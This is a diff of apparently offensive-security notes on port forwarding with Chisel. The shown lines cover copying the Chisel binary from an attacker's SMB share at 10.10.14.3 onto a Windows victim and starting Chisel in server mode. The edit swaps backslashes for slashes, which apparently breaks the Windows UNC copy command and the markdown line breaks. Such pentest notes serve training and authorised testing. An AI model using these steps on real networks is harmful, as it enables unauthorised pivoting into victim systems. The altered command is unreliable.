@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Offensive security notes for Port Forwarding Techniques, with
   practical commands, exploitation workflow, validation steps, and pentesting
@@ -77,7 +77,7 @@ On the victim machine, configure the Chisel client to forward port 631 back to t
 
 {% embed url="https://github.com/jpillora/chisel/releases" %}
 
-**Downloading and preparing files:**\
+**Downloading and preparing files:**/
 We downloaded the compressed **Chisel** files, namely:
 
 * `chisel-linux`
@@ -90,12 +90,12 @@ We downloaded the compressed **Chisel** files, namely:
 After extracting the files, transfer the **Chisel** binary to the Windows target:
 
 ```bash
-copy \\10.10.14.3\smb\chisel-windows.exe chisel-windows.exe
+copy //10.10.14.3/smb/chisel-windows.exe chisel-windows.exe
 ```
 
 <figure><img src="../.gitbook/assets/image (2493).png" alt=""><figcaption></figcaption></figure>
 
-**Listening on the attacking machine with Chisel:**\
+**Listening on the attacking machine with Chisel:**/
 Launch **Chisel** in server mode on the attacking machine on port 8888:
 
 ```bash
